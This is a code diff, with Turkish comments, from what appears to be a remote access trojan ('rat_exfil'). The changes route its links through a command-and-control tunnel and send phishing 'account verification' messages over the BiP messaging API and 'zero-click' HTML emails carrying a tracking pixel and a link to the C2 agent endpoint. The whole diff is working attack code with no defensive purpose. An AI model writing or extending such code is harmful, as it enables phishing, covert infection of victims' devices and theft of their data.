@@ -38,7 +38,19 @@ console = Console()
 OUT_ROOT = "rat_exfil"
 SESSIONS_FILE = "sessions.json"
 C2_PORT = 8443
-C2_TUNNEL = "sveyat-rat.trycloudflare.com"
+C2_TUNNEL = "sveyat-rat.trycloudflare.com"  # varsayılan; c2_sunucu gerçek tünel açınca güncellenir
+
+
+def _c2_url():
+    """Aktif C2 adresi — gerçek tünel varsa onu, yoksa varsayılanı döndür."""
+    try:
+        import c2_sunucu as _c2
+        u = getattr(_c2, "C2_TUNNEL", None)
+        if u and "trycloudflare" in u:
+            return u.rstrip("/")
+    except Exception:
+        pass
+    return "https://" + C2_TUNNEL + ":8443"
 
 # ═══════════════════════ GERÇEK CİHAZ/IP TESPİTİ ═══════════════════════
 # KANIT: ipinfo.io (gerçek IP/geo/ISP) + User-Agent parsing (gerçek cihaz)
@@ -821,7 +833,7 @@ def _bip_zero_click(tel):
     url = "https://api.bip.com/v1/messages"
     payload = json.dumps({
         "to": f"90{tel}",
-        "message": "Hesabınız için doğrulama: https://sveyat-rat.trycloudflare.com:8443/agent",
+        "message": f"Hesabınız için doğrulama: {_c2_url()}/agent",
         "type": "text",
     }).encode()
     try:
@@ -873,8 +885,9 @@ def _email_zero_click(tel, email=None, smtp=None):
     msg_id = email.utils.make_msgid(domain="sveyat-rat.com")
     msg["Message-ID"] = msg_id
     # MHTML/HTML payload (zero-click — mail client otomatik render)
-    html = ("<html><body><img src='https://sveyat-rat.trycloudflare.com:8443/pixel' "
-            "width=1 height=1><a href='https://sveyat-rat.trycloudflare.com:8443/agent'></a>"
+    _u = _c2_url()
+    html = (f"<html><body><img src='{_u}/pixel' "
+            f"width=1 height=1><a href='{_u}/agent'></a>"
             "</body></html>")
     msg.attach(email.mime.text.MIMEText(html, "html"))
     if smtp and smtp.get("host"):
